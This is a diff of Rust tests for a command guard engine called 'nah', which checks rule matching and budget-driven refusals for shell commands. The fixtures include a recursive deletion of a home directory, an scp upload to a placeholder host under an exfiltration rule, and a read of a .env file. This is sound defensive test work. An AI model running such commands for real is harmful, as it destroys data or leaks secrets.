@@ -4,13 +4,17 @@ use nah_effinterp::{
     DeclaredSourceObservations, EvidenceBudget, RefusalKind, SelectedInput, SourceObservation,
     SourceProvider,
 };
-use nah_proto::ctx::{AbsolutePath, Ctx, Platform, SchemaVersion, TrustProjection};
+use nah_proto::ctx::{AbsolutePath, Ctx, Platform, SchemaVersion};
 use nah_proto::effects::{EffectGraph, FactPayload, FilesystemOperation, Knowledge};
 use nah_proto::tool::ToolCallInput;
 use serde_json::json;
 use std::collections::{BTreeMap, BTreeSet};
 use std::fs;
 use std::path::{Path, PathBuf};
+
+use super::observed_evidence::{
+    EvidenceAnalysis, build_observed_evidence, build_observed_evidence_for_test,
+};
 
 /// Appears in every helper body so a leak into evidence, provenance, or a bound
 /// observation is unambiguous.
@@ -19,12 +23,14 @@ const HELPER_BODY_MARKER: &str = "helper-body-marker-8f21";
 const WIPE_TARGET: &str = "/repo/data";
 
 fn context() -> Ctx {
+    context_with_home("/home/test")
+}
+
+fn context_with_home(home: &str) -> Ctx {
     Ctx::new(
         Platform::Linux,
-        AbsolutePath::new(Platform::Linux, "/home/test").unwrap(),
-        vec![],
-        vec![],
-        TrustProjection::new(vec![]).unwrap(),
+        AbsolutePath::new(Platform::Linux, home).unwrap(),
+        crate::catalog::all_rules_disabled(),
     )
     .unwrap()
 }
@@ -64,8 +70,16 @@ fn shell_input(cwd: &Path, command: &str) -> ToolCallInput {
     .unwrap()
 }
 
-fn analyze(input: SelectedInput<'_>, budget: &EvidenceBudget) -> super::EvidenceAnalysis {
-    super::analyze_with(input, &context(), budget, |request| {
+fn analyze(input: SelectedInput<'_>, budget: &EvidenceBudget) -> EvidenceAnalysis {
+    analyze_with_context(input, &context(), budget)
+}
+
+fn analyze_with_context(
+    input: SelectedInput<'_>,
+    context: &Ctx,
+    budget: &EvidenceBudget,
+) -> EvidenceAnalysis {
+    build_observed_evidence_for_test(input, context, budget, |request| {
         nah_observe::fulfill_with_git_timeout(request, nah_observe::TEST_GIT_TIMEOUT)
             .map_err(|_| "observation failed".to_owned())
     })
@@ -265,7 +279,7 @@ fn an_expired_budget_stops_source_reads_and_returns_a_typed_refusal() {
         BTreeMap::new(),
         BTreeMap::new(),
     );
-    let refusal = super::analyze_observed(
+    let refusal = build_observed_evidence(
         SelectedInput::Shell(&input),
         &context(),
         &budget,
@@ -284,13 +298,15 @@ fn an_expired_budget_stops_source_reads_and_returns_a_typed_refusal() {
     // evaluation: the shipped guards still read the established deletion,
     // whether the budget runs out in the bound round's environment
     // observation or in its full observation.
-    let input = shell_input(&root, "rm -rf ~");
+    let home = root.to_str().unwrap();
+    let home_context = context_with_home(home);
+    let input = shell_input(&root, &format!("rm -rf '{home}'"));
     for environment_requests_before_expiry in [1, 2] {
         let late_budget = EvidenceBudget::after(std::time::Duration::from_secs(30));
         let mut environment_requests = 0;
-        let late = super::analyze_with(
+        let late = build_observed_evidence_for_test(
             SelectedInput::Shell(&input),
-            &context(),
+            &home_context,
             &late_budget,
             |request| {
                 let observation =
@@ -308,7 +324,10 @@ fn an_expired_budget_stops_source_reads_and_returns_a_typed_refusal() {
             },
         )
         .unwrap();
-        assert!(late.guard_matches.matched("fs-outside-workspace-delete"));
+        assert!(
+            late.guard_matches
+                .matched("machine/outside-workspace-delete")
+        );
         assert_eq!(
             late.evidence.evaluation(),
             nah_proto::effects::EvaluationStatus::Refused {
@@ -336,7 +355,7 @@ fn an_expired_budget_stops_source_reads_and_returns_a_typed_refusal() {
         EvidenceBudget::after(std::time::Duration::from_secs(30))
             .with_observations(std::sync::Arc::new(resolver)),
     );
-    let walked = super::analyze_with(
+    let walked = build_observed_evidence_for_test(
         SelectedInput::Shell(&input),
         &context(),
         walk_budget.get().unwrap(),
@@ -349,8 +368,15 @@ fn an_expired_budget_stops_source_reads_and_returns_a_typed_refusal() {
         },
     )
     .unwrap();
-    assert!(walked.guard_matches.matched("fs-outside-workspace-delete"));
-    assert!(!walked.guard_matches.matched("fs-system-tree"));
+    assert!(
+        [
+            "machine/outside-workspace-delete",
+            "machine/outside-home-delete",
+        ]
+        .into_iter()
+        .any(|rule| walked.guard_matches.matched(rule))
+    );
+    assert!(!walked.guard_matches.matched("machine/system-files-modify"));
     assert_eq!(
         walked.evidence.evaluation(),
         nah_proto::effects::EvaluationStatus::Refused {
@@ -388,18 +414,80 @@ impl nah_effinterp::ObservationResolver for ExpireOnPath {
     }
 }
 
+#[test]
+fn make_redirect_timeout_delegates() {
+    use nah_proto::decision::Verdict;
+    use nah_proto::effinterp_proto::{ObservationOutcome, ObservationQuery, ObservationRefusal};
+
+    struct RefuseLogPath(&'static str);
+
+    impl nah_effinterp::ObservationResolver for RefuseLogPath {
+        fn observe(
+            &self,
+            query: &ObservationQuery,
+            _budget: nah_effinterp::ObservationBudget,
+        ) -> ObservationOutcome {
+            ObservationOutcome::Refused(match query {
+                ObservationQuery::Path { path } if path.ends_with("/build.log") => {
+                    ObservationRefusal::Limit {
+                        limit: self.0.to_owned(),
+                    }
+                }
+                _ => ObservationRefusal::Unobserved,
+            })
+        }
+    }
+
+    let (_workspace, root) = workspace(&[("Makefile", "all:\n\t@true\n".to_owned())]);
+    let input = shell_input(&root, "make -j2 > build.log 2>&1");
+    let ctx = Ctx::new(
+        Platform::Linux,
+        context().home().clone(),
+        nah_proto::ctx::GuardSettings::default(),
+    )
+    .unwrap();
+
+    for (limit, verdict) in [
+        ("invocation_deadline", Verdict::Delegate),
+        ("max_observation_requests", Verdict::Block),
+    ] {
+        let result = super::decide_with_evidence_budget(
+            &input,
+            None,
+            &ctx,
+            &Default::default(),
+            nah_policy::EnforcementMode::Normal,
+            false,
+            budget().with_observations(std::sync::Arc::new(RefuseLogPath(limit))),
+            None,
+            |request| {
+                nah_observe::fulfill_with_git_timeout(request, nah_observe::TEST_GIT_TIMEOUT)
+                    .map_err(|error| error.to_string())
+            },
+        );
+        assert_eq!(
+            result.core().verdict(),
+            verdict,
+            "{}",
+            result.core().reason()
+        );
+    }
+}
+
 /// A guard whose queries ran out of matcher work has not shown its danger
 /// absent. The analysis names it and refuses the evaluation, which a
 /// fail-closed hook blocks on, rather than reporting the guard as silent.
 #[test]
 fn exhausted_guard_work_refuses_the_evaluation() {
     let (_workspace, root) = workspace(&[]);
-    let input = shell_input(&root, "rm -rf ~");
-    let analysis = analyze(SelectedInput::Shell(&input), &budget());
+    let home = root.to_str().unwrap();
+    let context = context_with_home(home);
+    let input = shell_input(&root, &format!("rm -rf '{home}'"));
+    let analysis = analyze_with_context(SelectedInput::Shell(&input), &context, &budget());
     assert!(
         analysis
             .guard_matches
-            .matched("fs-outside-workspace-delete")
+            .matched("machine/outside-workspace-delete")
     );
     assert!(analysis.evaluation_refusal.is_none());
 
@@ -409,17 +497,17 @@ fn exhausted_guard_work_refuses_the_evaluation() {
         shared_steps: 0,
         ..nah_policy::QueryLimits::default()
     });
-    let analysis = analyze(SelectedInput::Shell(&input), &starved);
+    let analysis = analyze_with_context(SelectedInput::Shell(&input), &context, &starved);
     assert!(
         !analysis
             .guard_matches
-            .matched("fs-outside-workspace-delete")
+            .matched("machine/outside-workspace-delete")
     );
     assert!(
         analysis
             .guard_matches
             .exceeded
-            .contains(&"fs-outside-workspace-delete")
+            .contains(&"machine/outside-workspace-delete")
     );
     let refusal = analysis.evaluation_refusal.expect("evaluation refusal");
     assert_eq!(
@@ -433,6 +521,32 @@ fn exhausted_guard_work_refuses_the_evaluation() {
             code: "guard-work-limit",
         }
     );
+}
+
+/// A rule whose query could neither match nor rule out what Nah saw is named
+/// among the indeterminate rules, which an incomplete evaluation reads as
+/// guarded evidence: a binding clause that relates an upload to what it
+/// sends (`scp` of a source Nah cannot name), as well as a query answered for
+/// one effect (staging that file).
+#[test]
+fn indeterminate_rules_include_binding_and_per_effect_queries() {
+    let (_workspace, root) = workspace(&[]);
+    for (command, rule) in [
+        (
+            "scp \"$NAH_UNSET_SOURCE\" host.example.invalid:",
+            "exfiltration/secret-upload",
+        ),
+        ("git add \"$NAH_UNSET_SOURCE\"", "secrets/env-files-read"),
+    ] {
+        let input = shell_input(&root, command);
+        let analysis = analyze(SelectedInput::Shell(&input), &budget());
+        assert!(!analysis.guard_matches.matched(rule), "{command}");
+        assert!(
+            analysis.guard_matches.indeterminate.contains(&rule),
+            "{command}: {:?}",
+            analysis.guard_matches.indeterminate
+        );
+    }
 }
 
 #[test]
@@ -462,7 +576,7 @@ fn lazy_path_evidence_survives_link_changes_and_same_call_aliases_resolve() {
     let link = root.join(".env");
     std::os::unix::fs::symlink(root.join("first"), &link).unwrap();
     let input = shell_input(&root, "cat .env");
-    let initial = super::analyze_with(
+    let initial = build_observed_evidence_for_test(
         SelectedInput::Shell(&input), &context(), &budget(), |request| {
             // A later observation must not replace the fact used by the engine.
             assert!(!request.queries().iter().any(|query| matches!(query,
